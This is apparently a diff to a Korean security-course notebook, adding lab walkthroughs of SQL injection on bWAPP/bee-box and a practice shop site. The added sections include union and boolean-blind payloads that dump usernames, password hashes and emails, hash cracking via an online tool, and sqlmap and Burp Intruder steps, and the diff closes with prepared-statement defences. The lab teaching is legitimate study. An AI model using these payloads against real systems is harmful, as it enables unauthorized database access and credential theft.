@@ -285,6 +285,15 @@
   - [🐝 bee-box 실습](#-bee-box-실습-1)
     - [A1 \> SQL Injection(GET/Sesrch)](#a1--sql-injectiongetsesrch)
       - [level: low](#level-low-4)
+      - [level: high](#level-high)
+    - [A1 \> SQL Injection(GET/Select)](#a1--sql-injectiongetselect)
+      - [level: low](#level-low-5)
+    - [A1 \> SQL Injection - Blind - Boolean-Based](#a1--sql-injection---blind---boolean-based)
+      - [level: low](#level-low-6)
+        - [`sqlmap`을 이용한 SQL Injection](#sqlmap을-이용한-sql-injection)
+        - [포트폴리오 준비](#포트폴리오-준비)
+  - [굿모닝샵 실습](#굿모닝샵-실습)
+    - [작성자 입력 칸에 SQL Injection 하기](#작성자-입력-칸에-sql-injection-하기)
   - [입력값 검증 (Input Validation)](#입력값-검증-input-validation)
   - [Prepared Statement (SQL 바인딩)](#prepared-statement-sql-바인딩)
   - [화이트리스트 기반 쿼리 구조 통제](#화이트리스트-기반-쿼리-구조-통제)
@@ -4442,12 +4451,12 @@ HTML Entity로 한 번 치환해서 온다.
     ```sql
     SELECT * FROM movies WHERE title LIKE '%man%';
     ```
+    - 구조가 중요하지 테이블 명이 무엇인지 중요하지 않다.
 3. SQL 쿼리문 파괴 - Error, 500 응답
     ```sql
     SELECT * FROM movies WHERE title LIKE '%man'%';
     ```
     - 500 응답을 받은 것을 보고 SQL인젝션 공격이 가능할 것이라고 판단했다.
-
 4. SQL 인젝션 증명
     - 참 구문
         ```sql
@@ -4512,6 +4521,254 @@ SQL Injection할 때 싱글 쿼터(')를 자주 사용한다.
         - 버전 확인: `@@version`
         - 사용자 권한 확인: `user()`
         - 데이터베이스 확인: `database()`
+5. mysql database 정보 확인하기
+    ![1797916174620](image/application_security/1797916174620.png)<br>
+    - mysql database를 쓰면 무조건 information_schema가 있다. mysql database에 대한 메타 데이터가 있다. mysql database가 가지고 있는 데이터베이스 이름, 테이블 이름, 컬럼 이름을 가지고 있다.
+
+    ![1797916536589](image/application_security/1797916536589.png)
+    - information_schemas에 tables라는 테이블이 있다.
+    - tables 테이블의 TABLE_SCHEMA와 TABLE_NAME 컬럼이 존재한다.
+
+    ![1797916779359](image/application_security/1797916779359.png)
+    ```sql
+    SELECT * FROM movies WHERE title LIKE '%man' union select 1,table_schema,table_name,4,5,6,7 from information_schema.tables where table_schema='bWAPP'#%';
+    ```
+    - information_schema: 데이터베이스 이름
+    - tables: 테이블 이름
+    - 너무 많은 데이터가 조회되는 경우 where 절을 통해 필터링을 할 수 있다.
+6. users를 기준으로 해서 데이터 출력하기
+    - 데이터베이스 이름: bWAPP
+    - bWAPP 컬럼 이름: 
+        - COLUMNS에 컬럼에 대한 정보가 들어있다.
+    - SELECT * FROM COLUMNS WHERE TABLE_SCHEMA='bWAPP' AND TABLE_NAME='users';
+    - users db에 있는 컬럼 출력하기
+        ![1797918134132](image/application_security/1797918134132.png)
+        ```
+        man' UNION SELECT 1,TABLE_SCHEMA,TABLE_NAME,4,COLUMN_NAME,6,7 FROM information_schema.COLUMNS WHERE TABLE_SCHEMA='bWAPP' AND TABLE_NAME='users'#
+        ```
+    - users db에 있는 정보 출력하기
+        ![1797918279254](image/application_security/1797918279254.png)
+        `man' UNION SELECT 1,login,password,email,admin,6,7 from bWAPP.users#`
+        - 어떤 해시 알고리즘을 사용하는지 알려주는 도구
+            ```sql
+            ┌──(kali㉿kali)-[~]
+            └─$ hash-identifier 6885858486f31043e5839c735d99457f045affd0
+
+            Possible Hashs:
+            [+] SHA-1
+            [+] MySQL5 - SHA-1(SHA-1($pass))
+            ```
+            SHA-1은 취약한 알고리즘이다. 권고안에 따르면 SHA-2이상을 사용해야 한다.
+        - [SHA1 Decrypt](https://10015.io/tools/sha224-encrypt-decrypt) 검색 > Decrypt해보기
+            ![1797918789524](image/application_security/1797918789524.png)
+        - [암호 알고리즘 및 키 길이 이용 안내서(2018.12)](https://seed.kisa.or.kr/kisa/Board/38/detailView.do)
+
+#### level: high
+
+![1797918991821](image/application_security/1797918991821.png)
+
+작은 따옴표(')를 문자열로 인식하기 때문에 SQL Injection 취약점은 없다.
+
+### A1 > SQL Injection(GET/Select)
+
+#### level: low
+
+1. 기능 파악
+2. SQL 쿼리문 추측
+    ```
+    http://192.168.189.130/bWAPP/sqli_2.php?movie=3 and 1=1%23&action=go
+    ```
+3. SQL 쿼리문 파괴 - Error, 500 응답
+    ```
+    http://192.168.189.130/bWAPP/sqli_2.php?movie=3%27&action=go
+    ```
+4. SQL 인젝션 증명
+    - #은 항상 인코딩(%23)해서 보내야 한다.
+    - 참 구문
+        ```
+        http://192.168.189.130/bWAPP/sqli_2.php?movie=3 and 1=1%23&action=go
+        ```
+        - #: 주석처리
+    - 거짓 구문
+        ```
+        http://192.168.189.130/bWAPP/sqli_2.php?movie=3 and 1=2%23&action=go
+        ```
+        - 숫자 뒤에는 작은 따옴표가 올 필요가 없다.
+5. 데이터 추출
+    - Union - 컬럼 수를 알아야 한다. > 7개인 것 확인
+        ```sql
+        http://192.168.189.130/bWAPP/sqli_2.php?movie=0%20union%20select%201,2,3,4,5,6,7%23&action=go
+        ```
+        ![1797922089095](image/application_security/1797922089095.png)
+    - 테이블 정보 확인하는 방법
+        ```sql
+        192.168.189.130/bWAPP/sqli_2.php?movie=0 UNION SELECT 1,TABLE_SCHEMA,TABLE_NAME,4,5,6,7 FROM information_schema.TABLES WHERE TABLE_SCHEMA='bWAPP' LIMIT 2,1 %23&action=go
+        ```
+    - 컬럼 정보 확인하는 방법
+        ```sql
+        192.168.189.130/bWAPP/sqli_2.php?movie=0 UNION SELECT 1,TABLE_SCHEMA,TABLE_NAME,4,5,6,7 FROM information_schema.TABLES WHERE TABLE_SCHEMA='bWAPP' LIMIT 1,1 %23&action=go
+        ```
+    - user 정보 확인하기
+        ```sql
+        192.168.189.130/bWAPP/sqli_2.php?movie=0 UNION SELECT 1,login,password,4,admin,6,7 FROM bWAPP.users LIMIT 2,1 %23&action=go
+        ```
+
+### A1 > SQL Injection - Blind - Boolean-Based
+
+#### level: low
+
+1. 데이터베이스가 bWAPP일 때, 데이터베이스 이름의 길이 몇 글자야? ... 5글자야? True 이런 식으로 알 수 있다.
+2. 데이터베이스 이름 첫 글자가 뭐야? a, b, c, ...
+
+1. 기능 파악
+2. SQL 쿼리문 추측
+    ```sql
+    SELECT * FROM movies WHERE title = 'iron man';
+    ```
+    - 구조가 중요하지 테이블 명이 무엇인지 중요하지 않다.
+3. SQL 쿼리문 파괴 - Error, 500 응답
+    ```sql
+    SELECT * FROM movies WHERE title = 'iron man';
+    ```
+4. SQL 인젝션 증명
+    - AND 연산자
+        - 참 구문
+            ```sql
+            SELECT * FROM movies WHERE title = 'iron man' and 1=1# %';
+            ```
+        - 거짓 구문
+            ```sql
+            SELECT * FROM movies WHERE title = 'iron man' and 1=2# %';
+            ```
+    - OR 연산자
+        - 참 구문
+            ```sql
+            SELECT * FROM movies WHERE title = 'iron man' or 1=2# %';
+            ```
+        - 거짓 구문
+            ```sql
+            SELECT * FROM movies WHERE title = 'man' or 1=2# %';
+            ```
+        - 실무에서는 or 연산자는 모든 데이터가 출력된다. 이로 인해 데이터베이스에 큰 부담이 생긴다. 그래서 or 연산자를 사용하기 전에 담당자와 소통을 통해 참인 값을 물어봐야 한다.
+5. 데이터 추출
+    - Union - 컬럼 수를 알아야 한다.
+        ```sql
+        SELECT * FROM movies WHERE title LIKE '%man' union select 1,2,3,4,5%';
+        ```
+        ![1797907406006](image/application_security/1797907406006.png)
+    - 데이터베이스는 몇 글자니?
+        ```sql
+        SELECT * FROM movies WHERE title = 'iron man' and length(database())=5# %';
+        ```
+    - 첫 글자는 무슨 문자니?
+        ```sql
+        SELECT * FROM movies WHERE title = 'iron man' AND substring(database(),1,1)='b'# %';
+        ```
+        - ascii로 숫자로 알아낸 다음 범위를 좁혀 가는 것이 더 빠르다.
+            ![1797925773905](image/application_security/1797925773905.png)
+    - 두 번째 글자는 무엇일까?
+        ```sql
+        SELECT * FROM movies WHERE title = 'iron man' AND ascii(substring(database(),2,1))>81# %';
+        ```
+        ```sql
+        SELECT * FROM movies WHERE title = 'iron man' AND ascii(substring(database(),2,1))=87# %';
+        ```
+        - [ASCII Table](https://www.ascii-code.com/)
+        - 자동화 도구: `sqlmap`, python
+
+##### `sqlmap`을 이용한 SQL Injection
+
+1. sqlmap 접속: `sudo sqlmap -h` 
+    - 더 자세한 내용: `sudo sqlmap -hh`
+
+Q. 문제를 하려면 --cookie를 반드시 지정해줘야 한다. 이유? <br>
+A. 로그인을 해야 bee-box의 검색 기능을 사용할 수 있다.
+sudo sqlmap -h
+
+2. 명령어 입력
+    ![1797926925529](image/application_security/1797926925529.png)
+    - `-u`: iron man 검색 요청
+    - `--cookie`: 요청 보낸 쿠키 값
+        ![1797926803744](image/application_security/1797926803744.png)
+    - `-dbs`
+    - `--flush-session`: 처음 돌릴 때 사용한다.
+    - -batch: 기본 설정으로 sqlmap을 돌리겠다.
+    - 원래는 파라미터값까지 전달해 주는 것이 좋으나 실습에서는 파라미터가 2개 밖에 없으므로 따로 부여하지 않았다.
+    
+    데이터베이스를 찾았다.<br>
+    ![1797926991538](image/application_security/1797926991538.png)
+
+    bWAPP에 있는 테이블 정보 출력<br>
+    ![1797927095847](image/application_security/1797927095847.png)
+
+    테이블 결과를 확인할 수 있다.<br>
+    ![1797927137553](image/application_security/1797927137553.png)
+
+    users 테이블의 컬럼 출력하기.<br>
+    ![1797927217842](image/application_security/1797927217842.png)
+    ![1797927247888](image/application_security/1797927247888.png)
+
+    덤프 떠보기
+    ![1797927284324](image/application_security/1797927284324.png)
+    ![1797927340287](image/application_security/1797927340287.png)
+
+    어떤 sql 구문으로 공격하는지 알 수 있다.
+    ![1797927565504](image/application_security/1797927565504.png)
+    ![1797927622526](image/application_security/1797927622526.png)
+    - `TDESENCRYPT(NULL, NULL) IS NULL`처럼 DBMS별 특정 함수에 NULL을 넣어 호출하는 구문이다.
+    - 함수에 NULL을 넣으면 결과도 NULL이 나오는 규칙을 이용해, 해당 함수가 존재하면 조건이 항상 참(true)이 되도록 만든 테스트 구문이다.
+    - 함수가 없으면 SQL 에러가 발생해 응답이 달라지므로, 이 차이로 sqlmap이 백엔드 DBMS 종류를 자동으로 판별(fingerprinting)한다.
+    
+##### 포트폴리오 준비
+
+1. Union 기법 
+2. Blind 기법
+3. (할 수 있다면) OOB
+
+## 굿모닝샵 실습
+
+### 작성자 입력 칸에 SQL Injection 하기
+
+![1797914016050](image/application_security/1797914016050.png)
+
+1. 기능 파악
+2. SQL 쿼리문 추측
+    ```sql
+    SELECT * FROM board where title like '%...%' and content='%...%' and name like '%...%';
+    ```
+3. SQL 쿼리문 파괴 - Error, 500 응답
+    ```sql
+    SELECT * FROM board where title like '%...%' and content='%...%' and name like '%'%';
+    ```
+4. SQL 인젝션 증명
+    - 참 구문
+        ```sql
+        SELECT * FROM board WHERE title LIKE '%test' and 1=1# %';
+        ```
+    - 거짓 구문
+        ```sql
+        SELECT * FROM board WHERE title LIKE '%test' and 1=2# %';
+        ```
+    - 보고서 작성: /gm/board_list.php의 searchstring에 취약점이 발견되었다.<br>
+        ![1797915110481](image/application_security/1797915110481.png)
+5. 데이터 추출
+    ```sql
+    SELECT * FROM board WHERE name LIKE '%attacker' order by 1# %';
+    ```
+    - Send to Intruder > order by 숫자 선택 > Add > Number range : TO 30 > Start Attack<br>
+        ![1797915343779](image/application_security/1797915343779.png)
+    - column 개수 확인
+        - 24개까지 응답이 length가 36318
+            ![1797915503568](image/application_security/1797915503568.png)
+        - 25개 부터 응답 length가 35412<br>
+            ![1797915515606](image/application_security/1797915515606.png)
+        - 컬럼의 개수가 24개이다.
+    - Union 출력 확인: `attacker' UNION SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24#`
+        ![1797915649992](image/application_security/1797915649992.png)
+        - 3, 4, 8, 7 열에 있는 데이터가 출력된다.
+    - 데이터 추출하기: `attacker' UNION SELECT 1,2,@@version,user(),5,6,7,database(),9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24#`
+        ![1797915864872](image/application_security/1797915864872.png)
+        - 날짜 또는 숫자만 출력되는 경우가 있다. 그래서 데이터 출력이 되지 않으면 데이터 타입을 점검할 필요가 있다.
 
 ## 입력값 검증 (Input Validation)
 
@@ -4594,3 +4851,5 @@ cursor.execute(f"SELECT * FROM users ORDER BY {sort}")
 
 - 값(Value) → **Prepared Statement**
 - 구조(Structure) → **화이트리스트 검증**
+
+가장 근본적인 대응 방안은 prepared statement를 사용하는 것이며, 추가로 입력값 검증을 함께 적용하면 더 안전하다.
